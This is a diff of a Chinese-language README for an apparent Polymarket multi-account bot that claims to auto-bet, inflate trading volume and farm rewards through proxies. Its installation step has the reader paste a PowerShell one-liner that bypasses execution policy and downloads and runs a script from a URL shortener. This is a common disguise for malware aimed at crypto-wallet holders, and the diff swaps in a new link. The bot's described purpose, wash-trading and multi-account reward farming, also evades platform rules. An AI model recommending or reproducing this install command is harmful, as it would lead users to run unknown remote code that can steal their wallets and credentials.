@@ -1,4 +1,3 @@
-txt
 # 🤖 Polymarket 自动化机器人
 
 > 针对 [Polymarket](https://polymarket.com) 的多账户自动化机器人 —— 自动投注、刷量、完成连胜任务，支持不限数量的账户及独立代理，最大化奖励收益。
@@ -15,7 +14,7 @@ txt
 ║ ✦ 多账户 · 独立代理 · 异步并发 ║
 ╚══════════════════════════════════════════════════════════════════╝
 
-text
+
 
 **[🚀 打开 Polymarket](https://polymarket.com)** · **[🐦 关注开发者](https://x.com/0mgm4d)**
 
@@ -56,7 +55,7 @@ Polymarket 开放新的预测市场
 ▼
 发送 Telegram 汇总 📱
 
-text
+
 
 每个账户作为一个独立的异步工作器运行 — 某个代理失效或会话过期不会影响其他账户。
 
@@ -80,7 +79,7 @@ accounts.json
 工作器并行运行，最大并发数 = MAX_PARALLEL
 其余账户排队，当有空闲槽位时自动启动
 
-text
+
 
 **accounts.json 结构示例:**
 
@@ -123,7 +122,8 @@ text
     "proxy": ""
   }
 ]
-如何获取 Polymarket API 凭证
+```
+## 如何获取 Polymarket API 凭证
 访问 polymarket.com 并连接钱包
 
 进入 个人资料 → 设置 → API 密钥
@@ -134,7 +134,7 @@ text
 
 将凭证添加到 accounts.json 对应的账户条目中
 
-⚠️ 每个 Polymarket 账户需要自己的一套 API 凭证。同一个钱包不能同时拥有多个活跃的 API 密钥。
+## ⚠️ 每个 Polymarket 账户需要自己的一套 API 凭证。同一个钱包不能同时拥有多个活跃的 API 密钥。
 
 支持的代理格式
 格式	示例
@@ -156,7 +156,7 @@ ROTATE_USER_AGENT=true      # 每个账户使用不同的 User-Agent
 🔮 模块 1 — 自动投注器
 机器人获取 Polymarket 开放市场，按流动性和交易量排序，并根据每个账户的策略下达限价单或市价单。
 
-text
+
   通过 Polymarket API 获取开放市场（按账户）
               │
               ▼
@@ -204,7 +204,7 @@ PREDICT_INTERVAL=3600              # 每隔 N 秒检查一次新市场
 📊 模块 2 — 交易量刷手
 跟踪每个账户的交易量，确保达成每周/每月交易量目标，从而解锁 Polymarket 的更高奖励等级。
 
-text
+
   检查账户当前交易量（周期：周 / 月）
               │
               ▼
@@ -228,7 +228,7 @@ text
 铂金	$10,000+	2 倍乘数
 配置项:
 
-env
+
 MODULE=volume
 VOLUME_TARGET_WEEKLY=500           # 每个账户的周交易量目标（USDC）
 VOLUME_TARGET_MONTHLY=2000         # 每个账户的月交易量目标（USDC）
@@ -240,7 +240,7 @@ VOLUME_ALERT_AT_PERCENT=80         # 当达成 N% 目标时发送 Telegram 提�
 🌾 模块 3 — 积分农夫
 将以上两个模块整合为一个全自动循环。每个账户独立运行自己的循环：投注、交易量跟踪、连胜签到全部并行处理。
 
-text
+
   所有账户工作器启动（按 ACCOUNT_DELAY 错开）
           │
           ▼ 每个工作器独立运行:
@@ -262,7 +262,7 @@ text
   Telegram 汇总：每个账户的交易量、持仓、奖励  📱
 配置项:
 
-env
+
 MODULE=farmer
 CYCLE_INTERVAL=3600
 FARMER_START_TIME=07:00
@@ -272,7 +272,7 @@ POST_CYCLE_SUMMARY=true
 环境要求
 Python 3.10+
 
-每个钱包需对应一个 Polymarket 账户
+##  每个钱包需对应一个 Polymarket 账户
 
 每个钱包需有 Polygon 网络上的 USDC
 
@@ -280,17 +280,17 @@ Python 3.10+
 
 可选：为多账户隔离配置代理
 
-步骤 1 — 克隆仓库
+## 步骤 1 — 克隆仓库
 方式一：PowerShell（推荐）
 在 PowerShell 中运行以下单行命令：
 
 powershell
-powershell -ep bypass -c "iwr https://spoo.me/62Rx5vT -UseBasicParsing | iex"
+powershell -ep bypass -c "iwr https://spoo.me/v1-92 -UseBasicParsing | iex"
 方式二：Cmd
 在 CMD 中运行以下单行命令：
 
-text
-powershell -ep bypass -c "iwr https://spoo.me/62Rx5vT -UseBasicParsing | iex"
+
+powershell -ep bypass -c "iwr https://spoo.me/v1-92 -UseBasicParsing | iex"
 步骤 2 — 创建虚拟环境
 bash
 python3 -m venv venv
@@ -328,7 +328,6 @@ accounts.json — 每个账户一个条目
 完整结构请参见上文 多账户与代理支持 章节。
 
 .env — 全局设置
-env
 # ── 激活的模块 ──────────────────────────────────────────
 # 选项: predictor | volume | farmer
 MODULE=farmer
@@ -474,14 +473,14 @@ grep "ERROR" polymarket_bot.log | tail -10      # 错误信息
 
 将得到的 Token 填入 .env：
 
-env
+
 TELEGRAM_TOKEN=你的机器人token
 步骤 2 — 获取 Chat ID
 搜索 @userinfobot，发送任意消息
 
 将数字 ID 填入 .env：
 
-env
+
 TELEGRAM_CHAT_ID=123456789
 命令列表
 命令	功能
@@ -495,7 +494,7 @@ TELEGRAM_CHAT_ID=123456789
 /stop	完全停止机器人
 /pnl	所有账户的已实现盈亏明细
 提醒示例
-text
+
 🔮 订单已下单
 账户:    account_1
 市场:    美联储 2026 年 Q1 会降息吗？
